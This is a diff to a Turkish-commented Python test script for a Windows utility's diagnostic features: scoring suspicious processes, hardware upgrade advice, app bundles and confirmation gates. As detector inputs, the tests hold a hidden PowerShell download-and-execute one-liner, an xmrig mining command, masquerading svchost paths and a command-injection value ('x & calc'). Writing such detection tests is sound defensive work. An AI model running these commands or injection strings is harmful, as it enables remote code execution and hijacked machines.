@@ -474,12 +474,14 @@ from mergen.theme import theme  # noqa: E402
 from mergen.window import MainWindow  # noqa: E402
 theme.apply()
 tamga_sync.install(prefs, theme)
+prefs.set("doctor_tab", "upgrade")       # Teşhis açılınca yalnızca hızlı, salt okunur alt sekme
 w = MainWindow()
 w.show()
 app.processEvents()
 check("son sekme hatırlanır", w.current == "programs")
 keys = [c.key for c in w.page_classes]
-check("sekmeler", keys[:7] == ["system", "programs", "devices", "desk", "sensors", "performance", "processes"] and "tweaks" in keys)
+check("sekmeler", keys[:8] == ["system", "doctor", "programs", "devices", "desk", "sensors", "performance",
+                                "processes"] and "tweaks" in keys)
 check("Cihaz sekmesi (Windows güç ayarları her bilgisayarda)", "device" in keys)
 for k in keys:
     w.show_page(k)
@@ -1285,6 +1287,117 @@ for _sub in (r"\User Shell Folders", r"\Shell Folders", ""):
         pass
 shutil.rmtree(_prof, ignore_errors=True)
 shutil.rmtree(_tmpd, ignore_errors=True)
+
+print("teşhis (saf mantık + salt okunur; hiçbir süreç sonlandırılmaz, tarama / kurulum / silme başlatılmaz)")
+from mergen.collect import bundles as BU  # noqa: E402
+from mergen.collect import doctor as DR  # noqa: E402
+from mergen.collect import security as SEC  # noqa: E402
+from mergen.collect import upgrade as UP  # noqa: E402
+_sd = {"temp": [os.path.normcase(r"C:\Users\u\AppData\Local\Temp")], "downloads": [os.path.normcase(r"C:\Users\u\Downloads")],
+       "roaming_root": [os.path.normcase(r"C:\Users\u\AppData\Roaming")]}
+_sc, _r = SEC.evaluate({"name": "xmrig.exe", "exe": r"C:\Users\u\AppData\Local\Temp\x\xmrig.exe",
+                        "cmdline": "xmrig.exe -o stratum+tcp://pool.example:3333 --donate-level 1"},
+                       {"status": "unsigned"}, [("1.2.3.4", 3333)], {"cpu": 90, "gpu": 0, "window": False}, _sd)
+_codes = {c for c, _w, _t in _r}
+check("madenci: ad + komut + havuz portu + konum", {"miner_name", "miner_cmd", "pool_port", "location"} <= _codes
+      and SEC.level(_sc) == "high")
+_sc, _r = SEC.evaluate({"name": "svchost.exe", "exe": r"C:\Users\u\AppData\Roaming\svchost.exe", "cmdline": ""},
+                       {"status": "unsigned"}, (), {}, _sd)
+check("sistem adı yanlış klasörde = şüpheli", "masquerade" in {c for c, _w, _t in _r} and SEC.level(_sc) == "high")
+check("benzer ad yakalanır", SEC.lookalike("svch0st.exe") == "svchost.exe" and SEC.lookalike("scvhost.exe") ==
+      "svchost.exe" and SEC.lookalike("chrome.exe") is None and SEC.lookalike("svchost.exe") is None)
+_sc, _r = SEC.evaluate({"name": "svchost.exe", "exe": os.path.join(SEC.SYS32, "svchost.exe"), "cmdline": ""},
+                       {"status": "signed", "signer": "Microsoft Windows"}, (), {"cpu": 50, "window": False}, _sd)
+check("gerçek svchost temiz", _sc == 0)
+_sc, _r = SEC.evaluate({"name": "wmiprvse.exe", "exe": os.path.join(SEC.SYS32, "wbem", "WmiPrvSE.exe"), "cmdline": ""},
+                       {"status": "signed", "signer": "Microsoft Windows"}, (), {}, _sd)
+check("wbem\\WmiPrvSE temiz", _sc == 0)
+_sc, _r = SEC.evaluate({"name": "tool.exe", "exe": r"C:\Users\u\Downloads\tool.exe", "cmdline": ""},
+                       {"status": "signed", "signer": "Some Vendor"}, (), {}, _sd)
+check("imzalı programın yalnızca konum belirtisi sayılmaz", _sc == 0)
+_sc, _r = SEC.evaluate({"name": "powershell.exe", "exe": os.path.join(SEC.SYS32, "powershell.exe"),
+                        "cmdline": "powershell -w hidden -c iex (New-Object Net.WebClient).DownloadString('http://x')"},
+                       {"status": "signed", "signer": "Microsoft Windows"}, (), {}, _sd)
+check("gizli indir-çalıştır betiği", "script" in {c for c, _w, _t in _r})
+_sc, _r = SEC.evaluate({"name": "game.exe", "exe": r"D:\Games\game.exe", "cmdline": ""}, {"status": "unsigned"},
+                       (), {"gpu": 95, "window": True}, _sd)
+check("pencereli oyunun ekran kartı kullanımı şüpheli değil", SEC.level(_sc) in ("", "low"))
+check("konum türü", SEC.location_kind(r"C:\Users\u\AppData\Roaming\a.exe", _sd) == "roaming_root"
+      and SEC.location_kind(r"C:\Users\u\AppData\Roaming\Vendor\a.exe", _sd) == "")
+_g = SEC.group_by_name([{"pid": 1, "name": "a.exe", "cpu": 10, "gpu": 5, "mem": 10, "io": 1, "window": False},
+                        {"pid": 2, "name": "A.exe", "cpu": 20, "gpu": 30, "mem": 5, "io": 2, "window": True}])
+check("aynı adlılar toplanır", len(_g) == 1 and _g[0]["cpu"] == 30 and _g[0]["gpu"] == 30 and _g[0]["window"])
+check("Defender komutu dosya yoksa kurulmaz", SEC.defender_cmd("file", os.path.join(TMP, "yok.exe")) is None)
+
+_slots = {"slots": [{"name": "J_SSD1", "used_by": None, "gen": 3, "lanes": 4, "guess": True, "via": "pch", "gbs": 3.9,
+                     "sata": False},
+                    {"name": "J_SSD2", "used_by": "Disk", "gen": 4, "lanes": 4, "guess": False, "via": "cpu", "gbs": 7.9,
+                     "sata": False}], "external": ["TBT Type C"], "tb": True}
+_disks = [{"name": "Disk", "media": "SSD", "bus": "NVMe", "size": 512e9, "health": 0}]
+_st = UP.storage_advice(_slots, _disks, 430e9, True)
+check("yükseltme: boş yuvaya NVMe PCIe 3.0 x4 önerilir", any("PCIe 3.0 x4" in r["spec"] and "J_SSD1" in r["title"]
+                                                             for r in _st["recs"]))
+check("yükseltme: Thunderbolt kutusu", any("Thunderbolt" in r["spec"] for r in _st["recs"]))
+_full = {"slots": [dict(_slots["slots"][1])], "external": [], "tb": False}
+check("yükseltme: boş yuva yoksa değiştir önerisi", any(r["spec"].startswith("M.2 2280 NVMe PCIe 4.0")
+                                                       for r in UP.storage_advice(_full, _disks, 100e9, True)["recs"]))
+_hdd = UP.storage_advice({"slots": [], "external": [], "tb": False},
+                         [{"name": "HDD", "media": "HDD", "bus": "SATA", "size": 1e12}], 200e9, False)
+check("yükseltme: HDD → SSD ilk öneri", "SSD" in _hdd["recs"][0]["spec"])
+check("önerilen boyut", UP.suggest_size(430e9, 512e9) == 1 and UP.suggest_size(1.5e12) == 4)
+_GB = 1024 ** 3
+_one = [{"size": 8 * _GB, "type": "DDR4", "form": "SO-DIMM", "speed": 3200, "part": "X", "locator": "A"}]
+_m = UP.memory_advice(_one, 2, 32 * _GB, True)
+check("bellek: tek modülde aynısından ekle (çift kanal)", "DDR4 SO-DIMM 3200 MT/s, 8 GB" in _m["recs"][0]["spec"])
+_m = UP.memory_advice(_one * 2, 2, 32 * _GB, True)
+check("bellek: yuvalar doluysa 2 × 16 GB kit", any("2 × 16 GB kit" in r["spec"] for r in _m["recs"]))
+_m = UP.memory_advice([dict(_one[0], type="LPDDR5")], 0, 0, True)
+check("bellek: LPDDR lehimli", len(_m["recs"]) == 1 and not _m["recs"][0]["spec"])
+
+check("paket bulunur", "Git.Git" in BU.find("dev") and BU.find("7-zip") == ["7zip.7zip"] and BU.find("yok") == [])
+check("paket kimlikleri geçerli ve tekil",
+      all(BU.ID_RE.fullmatch(a["id"]) for b in BU.bundles() for a in b["apps"]))
+check("kurulum satırı geçersiz kimliği atar", "calc" not in BU.install_line(["Git.Git", "x & calc"]))
+from mergen.winutil import engine as _we  # noqa: E402
+_wids = {(v.get("winget") or "").lower() for v in _we.load("applications").values()}
+check("paket kimlikleri WinUtil listesinde", all(a["id"].lower() in _wids for b in BU.bundles() for a in b["apps"]))
+
+_f = DR.check_security({"defender": {"realtime": False, "av": False}, "products": [], "firewall": {"Public": False},
+                        "uac": False, "threats": []})
+check("check-up: koruma kapalı kritik, duvar / UAC uyarı",
+      {f["id"]: f["sev"] for f in _f} == {"av_off": "crit", "fw_off": "warn", "uac_off": "warn"})
+_f = DR.check_suspicious([{"name": "xmrig.exe", "level": "high", "codes": ["miner_name"], "reasons": ["r"]}])
+check("check-up: madenci kritik", _f[0]["id"] == "miner" and _f[0]["sev"] == "crit")
+_f = DR.check_hogs({"procs": [{"pid": 9, "name": "x.exe", "cpu": 60, "gpu": 0, "mem": 1, "io": 0, "window": False}]})
+check("check-up: arka planda kaynak yiyen uyarı", any(f["id"] == "hog_x.exe" for f in _f))
+check("puan", DR.score([{"sev": "crit"}, {"sev": "warn"}, {"sev": "ok"}]) == 67)
+
+code_, out_ = cli_run(["install", "basic", "--include-installed"])
+check("cli install --yes olmadan kurmaz", code_ == NEEDS_YES and "Google.Chrome" in out_)
+code_, out_ = cli_run(["install", "olmayan-paket", "--yes"])
+check("cli install bilinmeyen paket", code_ == 2)
+code_, out_ = cli_run(["defender-scan", "quick"])
+check("cli defender-scan --yes olmadan taramaz", code_ in (NEEDS_YES, 1))
+code_, out_ = cli_run(["bundles", "--json"])
+check("cli bundles", code_ == 0 and json.loads(out_)[0]["key"] == "basic")
+check("mcp IT araçları", {"checkup", "suspicious_processes", "resource_hogs", "upgrade_advice", "install_programs",
+                          "defender_scan", "cleanup_run"} <= {x["name"] for x in mcp.tool_list()})
+_inst = {x["name"]: x for x in mcp.tool_list()}
+check("mcp kurulum / silme yazma aracı", _inst["install_programs"]["annotations"]["destructiveHint"]
+      and _inst["cleanup_run"]["annotations"]["destructiveHint"] and _inst["checkup"]["annotations"]["readOnlyHint"])
+
+w.show_page("doctor")
+_dp = w.pages["doctor"]
+_ut = _dp.tab("upgrade")
+for _ in range(300):
+    app.processEvents()
+    if _ut.loaded:
+        break
+    time.sleep(0.05)
+check("teşhis: yükseltme alt sekmesi dolar", _ut.loaded and any(r["kind"] == "rec" for r in _ut.table.rows()))
+_it = _dp.tab("install")
+check("teşhis: hızlı kurulumda hiçbir şey seçili gelmez", _it._ids() == [])
+w.show_page("system")
 
 print()
 if fails:
